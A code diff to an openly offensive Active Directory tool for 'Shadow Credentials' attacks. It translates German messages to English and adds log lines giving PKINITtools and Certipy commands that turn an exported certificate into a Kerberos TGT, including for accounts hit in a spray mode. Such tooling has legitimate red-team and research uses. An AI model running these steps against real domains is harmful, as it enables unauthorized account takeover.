@@ -151,9 +151,9 @@ def export_pfx_with_cryptography(pem_cert_file, pem_key_file, pfx_password=None,
     with open(out_file, 'wb') as f:
         f.write(pfx_data)
 
-    print(f"[+] PFX exportiert nach: {out_file}")
+    print(f"[+] PFX exported to: {out_file}")
     if pfx_password is not None:
-        print(f"[i] Passwort für PFX: {pfx_password}")
+        print(f"[i] Password for PFX: {pfx_password}")
 
 
 def get_machine_name(args, domain):
@@ -526,7 +526,7 @@ class ShadowCredentials(object):
                     certificate.ExportPEM(path_to_files=path)
                     self.logger.success("Saved PEM certificate at path: %s" % path + "_cert.pem")
                     self.logger.success("Saved PEM private key at path: %s" % path + "_priv.pem")
-                    self.logger.info("A TGT can now be obtained with https://github.com/dirkjanm/PKINITtools")
+                    self.logger.info("A TGT can now be obtained with PKINITtools (https://github.com/dirkjanm/PKINITtools)")
                     self.logger.verbose("Run the following command to obtain a TGT")
                     self.logger.verbose("python3 PKINITtools/gettgtpkinit.py -cert-pem %s_cert.pem -key-pem %s_priv.pem %s/%s %s.ccache" % (path, path, target_domain if target_domain is not None else domain, self.target_samname, path))
                 elif export_type == "PFX":
@@ -547,9 +547,10 @@ class ShadowCredentials(object):
 
                     self.logger.success("Saved PFX (#PKCS12) certificate & key at path: %s" % out_pfx_file)
                     self.logger.info("Must be used with password: %s" % password)
-                    self.logger.info("A TGT can now be obtained with https://github.com/dirkjanm/PKINITtools")
-                    self.logger.verbose("Run the following command to obtain a TGT")
+                    self.logger.info("A TGT can now be obtained with PKINITtools (https://github.com/dirkjanm/PKINITtools) or Certipy (https://github.com/ly4k/Certipy)")
+                    self.logger.verbose("Run one of the following commands to obtain a TGT")
                     self.logger.verbose("python3 PKINITtools/gettgtpkinit.py -cert-pfx %s -pfx-pass %s %s/%s %s.ccache" % (out_pfx_file, password, target_domain if target_domain is not None else domain, self.target_samname, path))
+                    self.logger.verbose("certipy auth -pfx %s -password %s -username %s -domain %s -dc-ip <DC_IP>" % (out_pfx_file, password, self.target_samname, target_domain if target_domain is not None else domain))
             else:
                 if self.ldap_session.result['result'] == 50:
                     self.logger.error('Could not modify object, the server reports insufficient rights: %s' % self.ldap_session.result['message'])
@@ -610,12 +611,13 @@ class ShadowCredentials(object):
         if not targets_owned:
             self.logger.warning("No user object was modified during the spray")
         else:
-            self.logger.info("A TGT can now be obtained with https://github.com/dirkjanm/PKINITtools")
-            self.logger.verbose("Run the following command to obtain a TGT")
+            self.logger.info("A TGT can now be obtained with PKINITtools (https://github.com/dirkjanm/PKINITtools) or Certipy (https://github.com/ly4k/Certipy)")
+            self.logger.verbose("Run one of the following commands to obtain a TGT")
             if export_type == "PEM":
                 self.logger.verbose("python3 PKINITtools/gettgtpkinit.py -cert-pem <USERNAME>_%s_cert.pem -key-pem <USERNAME>_%s_priv.pem %s/<USERNAME> <USERNAME>.ccache" % (path, path, target_domain if target_domain is not None else domain))
             elif export_type == "PFX":
                 self.logger.verbose("python3 PKINITtools/gettgtpkinit.py -cert-pfx <USERNAME>_%s.pfx -pfx-pass %s %s/<USERNAME> <USERNAME>.ccache" % (path, password, target_domain if target_domain is not None else domain))
+                self.logger.verbose("certipy auth -pfx <USERNAME>_%s.pfx -password %s -username <USERNAME> -domain %s -dc-ip <DC_IP>" % (path, password, target_domain if target_domain is not None else domain))
 
 
     def remove(self, device_id):
